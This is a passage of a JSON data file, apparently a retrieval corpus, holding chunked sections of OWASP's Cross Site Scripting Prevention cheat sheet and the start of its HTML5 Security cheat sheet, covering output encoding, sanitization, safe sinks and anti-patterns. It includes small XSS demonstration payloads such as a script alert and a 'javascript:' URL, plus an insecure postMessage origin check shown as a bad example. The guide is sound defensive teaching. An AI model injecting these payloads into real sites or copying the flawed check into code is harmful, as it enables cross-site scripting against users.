+      "text": "When you need to safely display data exactly as a user types it in, output encoding is recommended. Variables should not be interpreted as code instead of text. This section covers each form of output encoding, where to use it, and when you should not use dynamic variables at all.\n\nFirst, when you wish to display data as the user typed it in, start with your framework’s default output encoding protection. Automatic encoding and escaping functions are built into most frameworks.\n\nIf you’re not using a framework or need to cover gaps in the framework then you should use an output encoding library. Each variable used in the user interface should be passed through an output encoding function. A list of output encoding libraries is included in the appendix.\n\nThere are many different output encoding methods because browsers parse HTML, JS, URLs, and CSS differently. Using the wrong encoding method may introduce weaknesses or harm the functionality of your application.",
+      "hash": "90686ec0598c3d86c28ee0c940e5ee1f65539a7712cd778ce7fb168d37d16522"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding for “HTML Contexts”",
+      "chunkId": "xss-005",
+      "text": "“HTML Context” refers to inserting a variable between two basic HTML tags like a `<div>` or `<b>`. For example:\n\n```HTML\n<div> $varUnsafe </div>\n```\n\nAn attacker could modify data that is rendered as `$varUnsafe`. This could lead to an attack being added to a webpage. For example:\n\n```HTML\n<div> <script>alert`1`</script> </div> // Example Attack\n```\n\nIn order to add a variable to a HTML context safely to a web template, use HTML entity encoding for that variable.\n\nHere are some examples of encoded values for specific characters:\n\nWhen displaying text with JavaScript, assign it to the [`textContent` property](https://developer.mozilla.org/en-US/docs/Web/API/Node/textContent) of an ordinary element such as a `<div>`. This creates a text node without parsing HTML; it does not HTML-encode the value. Pass the original text without pre-encoding it. Do not use it for untrusted script or style content; [`HTMLScriptElement.textContent`](https://developer.mozilla.org/en-US/docs/Web/API/HTMLScriptElement/textContent) sets executable code.\n\n```HTML\n&    &amp;\n<    &lt;\n>    &gt;\n\"    &quot;\n'    &#x27;\n```",
+      "hash": "2e6b7cdc2def362c174e763498f05f041ffb7ea9d248785ca677c340e8b12e57"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding for “HTML Attribute Contexts”",
+      "chunkId": "xss-006",
+      "text": "Use HTML attribute encoding for data inserted into ordinary text attributes, such as `title` or `value`. Keep element and attribute names fixed. Attributes containing URLs, CSS, HTML, or JavaScript need controls for those additional contexts.\n\nThe placeholder below represents data already encoded for a quoted HTML attribute:\n\n```html\n<input value=\"ENCODED DATA\">\n```\n\n**Always surround attribute values with double (`\"`) or single (`'`) quotation marks.** Use your framework's or library's attribute encoder to protect the surrounding quotes and other HTML syntax. Spaces do not end a quoted value, so encoding every space or every non-alphanumeric character is unnecessary. The [HTML parsing rules](https://html.spec.whatwg.org/multipage/parsing.html#attribute-value-(double-quoted)-state) distinguish quoted values from unquoted ones, where whitespace ends the value.\n\nHTML attribute encoding alone does not protect JavaScript in an event-handler attribute: the HTML parser decodes character references before the JavaScript is interpreted. Encoding more characters as HTML entities does not remove that second context. Prefer `addEventListener()` with trusted handler functions and pass user values as data. For unavoidable legacy templates, follow the library's [documented JavaScript-in-HTML context](https://github.com/OWASP/owasp-java-encoder/blob/main/docs/contexts.md#encode-for-the-parser-that-receives-the-value) for data inside a quoted JavaScript string within a quoted HTML attribute; an encoder cannot make untrusted handler code safe.\n\nWhen updating an existing element from JavaScript, `element.setAttribute(\"title\", value)` assigns the value directly; it does not HTML-encode it. Do not pre-encode a runtime value for this ordinary text attribute. Keep the attribute name fixed and safe: [event-handler attributes and `srcdoc` can interpret their values as code or HTML](https://developer.mozilla.org/en-US/docs/Web/API/Element/setAttribute#security_considerations).",
+      "hash": "40d0523fe206e86954c2b7316e47b616d087c4cf99e39e974a0be08e6fe9fa15"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding for “JavaScript Contexts”",
+      "chunkId": "xss-007",
+      "text": "When a server template inserts string data into an inline script, use an encoder documented for both the JavaScript string and the enclosing HTML script. The placeholder below represents data already encoded for that location; the template supplies the quotes:\n\n```html\n<script>const message = \"ENCODED DATA\";</script>\n```\n\nDo not insert untrusted code, identifiers, or expressions. Use a maintained encoder and follow its context contract instead of escaping quotes manually or applying a generic `\\xHH` rule. The [OWASP Java Encoder context guide](https://github.com/OWASP/owasp-java-encoder/blob/main/docs/contexts.md#encode-for-the-parser-that-receives-the-value) distinguishes script blocks, quoted event-handler strings, and standalone JavaScript. Support for ordinary template literals depends on the library and version; it does not imply support for tagged templates or `${...}` expression bodies.\n\nThese encoders protect string placement, not subsequent use: passing the resulting value to `eval()` or another code-interpreting sink remains unsafe.\n\nFor JSON, verify that the `Content-Type` header is `application/json` and not `text/html` to prevent XSS.",
+      "hash": "c5145c1a94ffb4b6fd870f180f39727cd96a6e551dc0a90e74179f79ed5a6e7d"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding for “CSS Contexts”",
+      "chunkId": "xss-008",
+      "text": "“CSS Contexts” refer to data inserted into CSS, such as inline styles or style sheets. Do not interpolate untrusted data directly into CSS source, including selectors, property names, or declaration blocks. Placing data inside a CSS property value does not by itself make arbitrary input safe, because the input may alter the intended CSS syntax.\n\n```HTML\n<style> selector { property : $varUnsafe; } </style>\n<style> selector { property : \"$varUnsafe\"; } </style>\n<span style=\"property : $varUnsafe\">Oh no</span>\n```\n\nWhen dynamic styling is needed, use a CSSOM API such as [`element.style.setProperty()`](https://developer.mozilla.org/en-US/docs/Web/API/CSSStyleDeclaration/setProperty) with a fixed property name and a value constrained by an allowlist specific to that property. The API sets a CSS property value, but does not validate whether that value is appropriate for your application's security requirements. Properties that can load resources, such as `background-image`, require separate URL validation against the schemes and destinations your application permits.",
+      "hash": "0274b5d2c1cb71dcf46da09966d3adc4204999ef7d5b0379bb37dcbc40b89e4f"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding for “URL Contexts”",
+      "chunkId": "xss-009",
+      "text": "“URL Contexts” refer to variables placed into a URL. Most commonly, a developer will add a parameter or URL fragment to a URL base that is then displayed or used in some operation. Use URL Encoding for these scenarios.\n\n```HTML\n<a href=\"http://www.owasp.org?test=$varUnsafe\">link</a >\n```\n\nEncode all characters with the `%HH` encoding format. Make sure any attributes are fully quoted, same as JS and CSS.",
+      "hash": "f30bc9c1edd0c487c5cd4d16e6ddf020c6d5e5df6341c242545099919f0186eb"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Common Mistake",
+      "chunkId": "xss-010",
+      "text": "There will be situations where you use a URL in different contexts. The most common one would be adding it to an `href` or `src` attribute of an `<a>` tag. In these scenarios, you should do URL encoding, followed by HTML attribute encoding.\n\n```HTML\nurl = \"https://site.com?data=\" + urlencode(parameter)\n<a href='attributeEncode(url)'>link</a>\n```\n\nWhen using JavaScript to construct a URL, use [`encodeURIComponent()`](https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/encodeURIComponent) to encode each untrusted query parameter value. It encodes a URL component; it does not validate a complete URL.\n\n[Base64url](https://www.rfc-editor.org/rfc/rfc4648.html#section-5) represents bytes using a URL-safe alphabet. Protocols such as [JSON Web Tokens (JWTs)](JSON_Web_Token_Cheat_Sheet.md) use an [unpadded form](https://www.rfc-editor.org/rfc/rfc7515.html#section-2) that `encodeURIComponent()` leaves unchanged. Use base64url only when the receiver expects it. After decoding, apply the output encoding or sanitization required by the destination context.",
+      "hash": "e7ca64a3c633c3413f75f000a2133c7c393a491300d96f274b68e3a5262d586f"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Dangerous Contexts",
+      "chunkId": "xss-011",
+      "text": "Output encoding is not perfect. It will not always prevent XSS. These locations are known as **dangerous contexts**. Dangerous contexts include:\n\n```HTML\n<script>Directly in a script</script>\n<!-- Inside an HTML comment -->\n<style>Directly in CSS</style>\n<div ToDefineAnAttribute=test />\n<ToDefineATag href=\"/test\" />\n```\n\nOther areas to be careful with include:\n\n- Callback functions\n- Where URLs are handled in code such as this CSS { background-url : “javascript:alert(xss)”; }\n- Untrusted JavaScript event-handler code (for example, an entire `onclick` value). Prefer trusted functions registered with `addEventListener()`; see the HTML Attribute Contexts section for legacy string interpolation.\n- Unsafe JS functions like `eval()`, `setInterval()`, `setTimeout()`\n\nDon't place variables into dangerous contexts as even with output encoding, it will not prevent an XSS attack fully.",
+      "hash": "0d8b803b803b6ee43f61ffc02de6c3f9853fea7a6d2258d00b13ec7568e0f08f"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "HTML Sanitization",
+      "chunkId": "xss-012",
+      "text": "When users need to author HTML, developers may let users change the styling or structure of content inside a WYSIWYG editor. Output encoding in this case will prevent XSS, but it will break the intended functionality of the application. The styling will not be rendered. In these cases, HTML Sanitization should be used.\n\nHTML Sanitization will strip dangerous HTML from a variable and return a safe string of HTML. OWASP recommends [DOMPurify](https://github.com/cure53/DOMPurify) for HTML Sanitization.\n\n```js\nlet clean = DOMPurify.sanitize(dirty);\n```\n\nThere are some further things to consider:\n\n- If you sanitize content and then modify it afterwards, you can easily void your security efforts.\n- If you sanitize content and then send it to a library for use, check that it doesn’t mutate that string somehow. Otherwise, again, your security efforts are void.\n- You must regularly patch DOMPurify or other HTML Sanitization libraries that you use. Browsers change functionality and bypasses are being discovered regularly.",
+      "hash": "6b768be925d2161b4698cdc53c8d658a86342582b7007ced0ff621c7df791668"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Safe Sinks",
+      "chunkId": "xss-013",
+      "text": "Security professionals often talk in terms of sources and sinks. If you pollute a river, it'll flow downstream somewhere. It’s the same with computer security. XSS sinks are places where variables are placed into your webpage.\n\nThankfully, many sinks where variables can be placed are safe. This is because these sinks treat the variable as text and will never execute it. Try to refactor your code to remove references to unsafe sinks like innerHTML, and instead use textContent or value.\n\n```js\nelem.textContent = dangerVariable;\nelem.insertAdjacentText(\"beforeend\", dangerVariable);\nelem.className = dangerVariable;\nelem.setAttribute(safeName, dangerVariable);\nformfield.value = dangerVariable;\ndocument.createTextNode(dangerVariable);\nelem.innerHTML = DOMPurify.sanitize(dangerVar);\n```\n\n`document.createElement()` is not a text sink: its argument selects the element name. Use a constant or allowlist for that name; do not pass untrusted input directly. [The `createElement()` documentation](https://developer.mozilla.org/en-US/docs/Web/API/Document/createElement) describes this argument.\n\n```js\nconst allowedTags = new Set([\"p\", \"span\"]);\nconst tagName = allowedTags.has(input) ? input : \"span\";\nconst element = document.createElement(tagName);\n```\n\nCreating an element does not execute its name as markup, but the selected element still has browser-defined behavior.\nFor example, a dynamically created `script` element can execute when later code populates and inserts it ([HTML Standard](https://html.spec.whatwg.org/multipage/scripting.html#the-script-element)).\nTreat subsequent content and attribute assignments as separate security decisions.\n\nValidate attributes separately. Allowing a tag name does not make later DOM operations safe.\n\n[`insertAdjacentText()`](https://developer.mozilla.org/en-US/docs/Web/API/Element/insertAdjacentText) requires a position and a text value. In the example, `\"beforeend\"` appends a text node inside the element. Use text sinks on ordinary elements, not script or style elements.\n\nThere is no universally safe list of HTML attributes. Safety depends on the element, attribute, value, and how the value is used. Keep element and attribute names fixed, and apply the context-specific protections described above. In particular, URL-bearing attributes require URL validation, while attributes that interpret code or HTML need protections appropriate to those contexts.",
+      "hash": "06de3530d3efd4aeafb1d5e4f278e51b04b17647a534daebabe7c5250c410b4d"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Other Controls",
+      "chunkId": "xss-014",
+      "text": "Framework Security Protections, Output Encoding, and HTML Sanitization will provide the best protection for your application. OWASP recommends these in all circumstances.\n\nConsider adopting the following controls in addition to the above.\n\n- Cookie Attributes - These change how JavaScript and browsers can interact with cookies. Cookie attributes try to limit the impact of an XSS attack but don’t prevent the execution of malicious content or address the root cause of the vulnerability.\n- Content Security Policy - An allowlist that prevents content being loaded. It’s easy to make mistakes with the implementation so it should not be your primary defense mechanism. Use a CSP as an additional layer of defense and have a look at the [cheatsheet here](https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html).\n- Trusted Types - Where supported, enforce [Trusted Types](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API) using the Content Security Policy directive `require-trusted-types-for 'script'`. This makes covered DOM XSS injection sinks reject plain strings and require appropriately typed values created through policies. Trusted Types does not sanitize input by itself: policies must apply suitable validation or sanitization, and overly permissive policies can undermine the protection. Consider using the `trusted-types` CSP directive to restrict which policy names may be created. Check [MDN's browser compatibility information](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API#browser_compatibility) for your target browsers. A polyfill or tinyfill can help reuse policy code, but does not provide equivalent native sink-level enforcement in browsers that lack Trusted Types support.\n- Web Application Firewalls (WAFs) - WAFs can provide an additional layer of defense, but they cannot reliably prevent all XSS attacks or fix vulnerable application code. They may miss DOM-based XSS that occurs entirely in the browser. Do not rely on a WAF as a substitute for context-aware output encoding, safe DOM APIs, or HTML sanitization.",
+      "hash": "3deed1b67b7bc2fe88ba625b66e2eb8c591a63faf459b9662ed06b93aa4618dd"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "XSS Prevention Rules Summary",
+      "chunkId": "xss-015",
+      "text": "These snippets of HTML demonstrate how to render untrusted data safely in a variety of different contexts.\n\nData Type: String\nContext: HTML Body\nCode: `<span>UNTRUSTED DATA </span>`\nSample Defense: HTML Entity Encoding (rule \\#1)\n\nData Type: String\nContext: Safe HTML Attributes\nCode: `<input type=\"text\" name=\"fname\" value=\"UNTRUSTED DATA \">`\nSample Defense: Quote the value and use HTML attribute encoding. Keep attribute names fixed and use ordinary text attributes; apply additional controls for URL, CSS, HTML, or JavaScript values.\n\nData Type: String\nContext: GET Parameter\nCode: `<a href=\"/site/search?value=UNTRUSTED DATA \">clickme</a>`\nSample Defense: URL Encoding (rule \\#5).\n\nData Type: String\nContext: Untrusted URL in a SRC or HREF attribute\nCode: `<a href=\"UNTRUSTED URL \">clickme</a> <iframe src=\"UNTRUSTED URL \" />`\nSample Defense: Canonicalize input, URL Validation, Safe URL verification, Allow-list http and HTTPS URLs only (Avoid the JavaScript Protocol to Open a new Window), Attribute encoder.\n\nData Type: String\nContext: CSS Value\nCode: `HTML <div style=\"width: UNTRUSTED DATA ;\">Selection</div>`\nSample Defense: Strict structural validation (rule \\#4), CSS hex encoding, Good design of CSS features.\n\nData Type: String\nContext: JavaScript Variable\nCode: `<script>var currentValue='UNTRUSTED DATA ';</script> <script>someFunction('UNTRUSTED DATA ');</script>`\nSample Defense: Insert string data only inside a quoted string, using an encoder that also protects the enclosing HTML script context. Do not rely on quote escaping alone.\n\nData Type: HTML\nContext: HTML Body\nCode: `<div>UNTRUSTED HTML</div>`\nSample Defense: HTML validation (JSoup, AntiSamy, HTML Sanitizer...).\n\nData Type: String\nContext: DOM XSS\nCode: `<script>document.write(\"UNTRUSTED INPUT: \" + document.location.hash );<script/>`\nSample Defense: [DOM based XSS Prevention Cheat Sheet](DOM_based_XSS_Prevention_Cheat_Sheet.md) |",
+      "hash": "33eaacd3c59dcd3db322be1b7a3fc2cc8d229b9766ac7a6ffe0835209f408bc2"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding Rules Summary",
+      "chunkId": "xss-016",
+      "text": "The purpose of output encoding (as it relates to Cross Site Scripting) is to convert untrusted input into a safe form where the input is displayed as **data** to the user without executing as **code** in the browser. The following charts provides a list of critical output encoding methods needed to stop Cross Site Scripting.\n\nEncoding Type: HTML Entity\nEncoding Mechanism: Convert `&` to `&amp;`, Convert `<` to `&lt;`, Convert `>` to `&gt;`, Convert `\"` to `&quot;`, Convert `'` to `&#x27`\n\nEncoding Type: HTML Attribute Encoding\nEncoding Mechanism: Use a framework or library encoder for quoted HTML text attributes and surround the value with `\"` or `'`. Encoding every space or non-alphanumeric character is unnecessary. This does not validate URLs or encode JavaScript, CSS, or HTML contained in an attribute.\n\nEncoding Type: URL Encoding\nEncoding Mechanism: Use standard percent encoding, as specified in the [W3C specification](http://www.w3.org/TR/html401/interact/forms.html#h-17.13.4.1), to encode parameter values. Be cautious and only encode parameter values, not the entire URL or path fragments of a URL.\n\nEncoding Type: JavaScript Encoding\nEncoding Mechanism: Use a library encoder for JavaScript string data in the actual surrounding context. It must protect the string delimiters and, when embedded in HTML, the enclosing script or attribute. Follow the library's supported contexts; hex or Unicode escapes alone are not a substitute for that contract.\n\nEncoding Type: CSS Hex Encoding\nEncoding Mechanism: CSS encoding supports both `\\XX` and `\\XXXXXX` formats. To ensure proper encoding, consider these options: (a) Add a space after the CSS encode (which will be ignored by the CSS parser), or (b) use the full six-character CSS encoding format by zero-padding the value. For example, `A` becomes `\\41` (short format) or `\\000041` (full format). Alphanumeric characters (letters A to Z, a to z, and digits 0 to 9) remain unencoded.",
+      "hash": "0aaf0e877952b29e149526c818a17f5f0cd042d97563488f2c36dea8c94ea352"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Common Anti-patterns: Ineffective Approaches to Avoid",
+      "chunkId": "xss-017",
+      "text": "Defending against XSS is hard. For that reason, some have sought shortcuts to preventing XSS.\n\nWe're going to examine two common [anti-patterns](https://en.wikipedia.org/wiki/Anti-pattern) that frequently show up in ancient posts, but are still commonly cited as solutions in modern posts about XSS defense on programmer forums such as Stack Overflow and other developer hangouts.",
+      "hash": "62dbd007745ec3d17c8c5ab00695786d4d052499b321a6ee2f735d9aa8e23bd8"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Sole Reliance on Content-Security-Policy (CSP) Headers",
+      "chunkId": "xss-018",
+      "text": "First, let us be clear, we are a strong proponent of CSP when it is used properly. In the context of XSS defense, CSP works best when it it is:\n\n- Used as a defense-in-depth technique.\n- Customized for each individual application rather than being deployed as a one-size-fits-all enterprise solution.\n\nWhat we are against is a blanket CSP policy for the entire enterprise. Problems with that approach are:",
+      "hash": "3cff4308843d1c05b66cacc91ba72f1e95e22f2d797355c6e21a89d74c45746e"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 1 - Assumption Browser Versions Support CSP Equally",
+      "chunkId": "xss-019",
+      "text": "There usually is an implicit assumption that all the customer browsers support all the CSP constructs that your blanket CSP policy is using. Furthermore, this assumption often is done without testing the explicitly the `User-Agent` request header to see if it indeed is a supported browser type and rejecting the use of the site if it is not. Why? Because most businesses don't want to turn away customers if they are using an outdated browser that doesn't support some CSP Level 2 or Level 3 construct that they are relying on for XSS prevention.  (Statistically, almost all browsers support CSP Level 1 directives, so unless you are worried about Grandpa pulling out his old Windows 98 laptop and using some ancient version of Internet Explorer to access your site, CSP Level 1 support can probably be assumed.)",
+      "hash": "aee44e3c74d0bd8c3c09ce93c9264ccd97cf74b19bddb99cc9fe8c2e09857f7d"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 2 - Issues Supporting Legacy Applications",
+      "chunkId": "xss-020",
+      "text": "Mandatory universal enterprise-wide CSP response headers are inevitably going to break some web applications, especially legacy ones. This causes the business to push-back against AppSec guidelines and inevitably results in AppSec issuing waivers and/or security exceptions until the application code can be patched up. But these security exceptions allow cracks in your XSS armor, and even if the cracks are temporary they still can impact your business, at least on a reputational basis.",
+      "hash": "6ff9a9d6f81136b1b9a26b68f263d13b814edc00ac2f92542bb1a2e82c80cf63"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Reliance on HTTP Interceptors",
+      "chunkId": "xss-021",
+      "text": "The other common anti-pattern that we have observed is the attempt to deal with validation and/or output encoding in some sort of interceptor such as a Spring Interceptor that generally implements `org.springframework.web.servlet.HandlerInterceptor` or as a JavaEE servlet filter that implements `javax.servlet.Filter`. While this can be successful for very specific applications (for instance, if you validate that all the input requests that are ever rendered are only alphanumeric data), it violates the major tenet of XSS defense where perform output encoding as close to where the data is rendered is possible. Generally, the HTTP request is examined for query and POST parameters but other things HTTP request headers that might be rendered such as cookie data, are not examined. The common approach that we've seen is someone will call either `ESAPI.validator().getValidSafeHTML()` or `ESAPI.encoder.canonicalize()` and depending on the results will redirect to an error page or call something like `ESAPI.encoder().encodeForHTML()`. Aside from the fact that this approach often misses tainted input such as request headers or \"extra path information\" in a URI, the approach completely ignores the fact that the output encoding is completely non-contextual. For example, how does a servlet filter know that an input query parameter is going to be rendered in an HTML context (i.e., between HTML tags) rather than in a JavaScript context such as within a `<script>` tag or used with a JavaScript event handler attribute? It doesn't. And because JavaScript and HTML encoding are not interchangeable, you leave yourself still open to XSS attacks.\n\nUnless your filter or interceptor has full knowledge of your application and specifically an awareness of how your application uses each parameter for a given request, it can't succeed for all the possible edge cases. And we would contend that it never will be able to using this approach because providing that additional required context is way too complex of a design and accidentally introducing some other vulnerability (possibly one whose impact is far worse than XSS) is almost inevitable if you attempt it.\n\nThis naive approach usually has at least one of these four problems.",
+      "hash": "528a2dc2ff147400a8ea78267466f7afae1fec1b53170bca282c82b2a1361d21"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 1 - Encoding for specific context not satisfactory for all URI paths",
+      "chunkId": "xss-022",
+      "text": "One problem is the improper encoding that can still allow exploitable XSS in some URI paths of your application. An example might be a 'lastname' form parameter from a POST that normally is displayed between HTML tags so that HTML encoding is sufficient, but there may be an edge case or two where lastname is actually rendered as part of a JavaScript block where the HTML encoding is not sufficient and thus it is vulnerable to XSS attacks.",
+      "hash": "344615128f03bc8e9c8cbe33989ca620e41322cdf97a4b99e0eb595e6d1abfdb"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 2 - Interceptor approach can lead to broken rendering caused by improper or double encoding",
+      "chunkId": "xss-023",
+      "text": "A second problem with this approach can be the application can result in incorrect or double encoding. E.g., suppose in the previous example, a developer has done proper output encoding for the JavaScript rendering of lastname. But if it is already been HTML output encoded too, when it is rendered, a legitimate last name like \"O'Hara\" might come out rendered like \"O\\&#39;Hara\".\n\nWhile this second case is not strictly a security problem, if it happens often enough, it can result in business push-back against the use of the filter and thus the business may decide on disabling the filter or a way to specify exceptions for certain pages or parameters being filtered, which in turn will weaken any XSS defense that it was providing.",
+      "hash": "d21e1f07356e06a471734b85cb04a8b528be425fc32b4ac946a4159c0e9e262b"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 3 - Interceptors not effective against DOM-based XSS",
+      "chunkId": "xss-024",
+      "text": "The third problem with this is that it is not effective against DOM-based XSS. To do that, one would have to have an interceptor or filter scan all the JavaScript content going as part of an HTTP response, try to figure out the tainted output and see if it it is susceptible to DOM-based XSS. That simply is not practical.",
+      "hash": "6bdd7a868b9b8d990b03422a024dc1ca22d3a62a37b9581fcf87aeeeac40c83a"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Problem 4 - Interceptors not effective where data from responses originates outside your application",
+      "chunkId": "xss-025",
+      "text": "The last problem with interceptors is that they generally are oblivious to data in your application's responses that originate from other internal sources such as an internal REST-based web service or even an internal database. The problem is that unless your application is strictly validating that data _at the point that it is retrieved_ (which generally is the only point your application has enough context to do a strict data validation using an allow-list approach), that data should always be considered tainted. But if you are attempting to do output encoding or strict data validation all of tainted data on the HTTP response side of an interceptor (such as a Java servlet filter), at that point, your application's interceptor will have no idea of there is tainted data present from those REST web services or other databases that you used. The approach that generally is used on response-side interceptors attempting to provide XSS defense has been to only consider the matching \"input parameters\" as tainted and do output encoding or HTML sanitization on them and everything else is considered safe. But sometimes it's not? While it frequently is assumed that all internal web services and all internal databases can be \"trusted\" and used as it, this is a very bad assumption to make unless you have included that in some deep threat modeling for your application.\n\nFor example, suppose you are working on an application to show a customer their detailed monthly bill. Let's assume that your application is either querying a foreign (as in not part of your specific application) internal database or REST web service that your application uses to obtain the user's full name, address, etc. But that data originates from another application which you are assuming is \"trusted\" but actually has an unreported persistent XSS vulnerability on the various customer address-related fields. Furthermore, let's assume that you company's customer support staff can examine a customer's detailed bill to assist them when customers have questions about their bills. So nefarious customer decides to plant an XSS bomb in the address field and then calls customer service for assistance with the bill. Should a scenario like that ever play out, an interceptor attempting to prevent XSS is going to miss that completely and the result is going to be something much worse than just popping an alert box to display \"1\" or \"XSS\" or \"pwn'd\".",
+      "hash": "a520ed3cf71f815d552e6d2d7aa3bb2cff458cc566dfa2dc79f7eb8bde5f26b6"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Summary",
+      "chunkId": "xss-026",
+      "text": "One final note: If deploying interceptors / filters as an XSS defense was a useful approach against XSS attacks, don't you think that it would be incorporated into all commercial Web Application Firewalls (WAFs) and be an approach that OWASP recommends in this cheat sheet?",
+      "hash": "36db0e079a24baa093433ac502823c0e179920ae1d3e10edbf34206d4e9d2ad3"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Related Articles",
+      "chunkId": "xss-027",
+      "text": "See the [XSS Filter Evasion Cheat Sheet](XSS_Filter_Evasion_Cheat_Sheet.md) for examples that illustrate why filtering alone is insufficient.",
+      "hash": "470cea3d6bda939c7a5b6151b7b362861ac2bc435536a746ea1f9c847253c152"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "References",
+      "chunkId": "xss-028",
+      "text": "- [OWASP Java Encoder: Output Contexts and Boundaries](https://github.com/OWASP/owasp-java-encoder/blob/main/docs/contexts.md#encode-for-the-parser-that-receives-the-value)\n- [DOMPurify Documentation](https://github.com/cure53/DOMPurify)\n- [CSSStyleDeclaration: setProperty() method](https://developer.mozilla.org/en-US/docs/Web/API/CSSStyleDeclaration/setProperty)\n- [Trusted Types API](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API)",
+      "hash": "d1ff72dded244c40f43aeba9aaf39c104b5b3e8b555109357abe8b35db7245bf"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Introduction",
+      "chunkId": "html5-001",
+      "text": "The following cheat sheet serves as a guide for implementing HTML 5 in a secure fashion.",
+      "hash": "2acb7987249e2b4c810019b6d8d1981e8891e6d85f98c8500dcfb2424a99985c"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Web Messaging",
+      "chunkId": "html5-002",
+      "text": "Web Messaging (also known as Cross Domain Messaging) provides a means of messaging between documents from different origins in a way that is generally safer than the multiple hacks used in the past to accomplish this task. However, there are still some recommendations to keep in mind:\n\n- When posting a message, explicitly state the expected origin as the second argument to `postMessage` rather than `*` in order to prevent sending the message to an unknown origin after a redirect or some other means of the target window's origin changing.\n- The receiving page should **always**:\n    - Check the `origin` attribute of the sender to verify the data is originating from the expected location.\n    - Perform input validation on the `data` attribute of the event to ensure that it's in the desired format.\n- Don't assume you have control over the `data` attribute. A single [Cross Site Scripting](Cross_Site_Scripting_Prevention_Cheat_Sheet.md) flaw in the sending page allows an attacker to send messages of any given format.\n- Both pages should only interpret the exchanged messages as **data**. Never evaluate passed messages as code (e.g. via `eval()`) or insert it to a page DOM (e.g. via `innerHTML`), as that would create a DOM-based XSS vulnerability. For more information see [DOM based XSS Prevention Cheat Sheet](DOM_based_XSS_Prevention_Cheat_Sheet.md).\n- To assign the data value to an element, instead of using a insecure method like `element.innerHTML=data;`, use the safer option: `element.textContent=data;`\n- Check the origin properly exactly to match the FQDN(s) you expect. Note that the following code: `if(message.origin.indexOf(\".owasp.org\")!=-1) { /* ... */ }` is very insecure and will not have the desired behavior as `owasp.org.attacker.com` will match.\n- If you need to embed external content/untrusted gadgets and allow user-controlled scripts (which is highly discouraged), please check the information on [sandboxed frames](HTML5_Security_Cheat_Sheet.md#sandboxed-frames).",
+      "hash": "1f881dc6e3830ea58ab25cb5c642d3b48951058eb8b91db095f6b06a36abe39f"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Cross Origin Resource Sharing",
+      "chunkId": "html5-003",
